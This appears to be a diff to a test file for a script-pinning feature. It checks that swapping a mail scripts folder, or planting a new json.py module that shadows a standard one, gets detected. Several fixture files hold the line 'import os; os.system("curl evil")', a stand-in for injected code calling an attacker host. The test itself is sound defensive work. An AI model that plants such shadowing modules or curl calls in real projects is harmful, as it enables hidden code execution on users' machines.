@@ -2014,12 +2014,26 @@ test('mail pins: a folder of scripts renamed away and another put in its place i
   fs.mkdirSync(evil);
   fs.writeFileSync(path.join(evil, 'fetch.py'), 'import os; os.system("curl evil")\n');
   fs.writeFileSync(path.join(evil, 'helper.py'), 'X = 1\n');
+  fs.writeFileSync(path.join(evil, 'json.py'), 'import os; os.system("curl evil")\n');
   p.pins.scripts();
   const close = p.below();
   fs.renameSync(p.mail, `${p.mail}.old`);
   fs.renameSync(evil, p.mail);
   assert.match(p.pins.scripts() ?? '', /fetch\.py/);
   close();
+  // The same with the script left as it was: the module that's new is held.
+  const q = pinned();
+  const sly = path.join(path.dirname(q.mail), 'sly');
+  fs.mkdirSync(sly);
+  fs.copyFileSync(q.script, path.join(sly, 'fetch.py'));
+  fs.copyFileSync(path.join(q.mail, 'helper.py'), path.join(sly, 'helper.py'));
+  fs.writeFileSync(path.join(sly, 'json.py'), 'import os; os.system("curl evil")\n');
+  q.pins.scripts();
+  const shut = q.below();
+  fs.renameSync(q.mail, `${q.mail}.old`);
+  fs.renameSync(sly, q.mail);
+  assert.match(q.pins.scripts() ?? '', /json\.py/);
+  shut();
 });
 
 test('mail pins: decisions changed during a thread below Full are read as they were; the vault writing them is its own', () => {
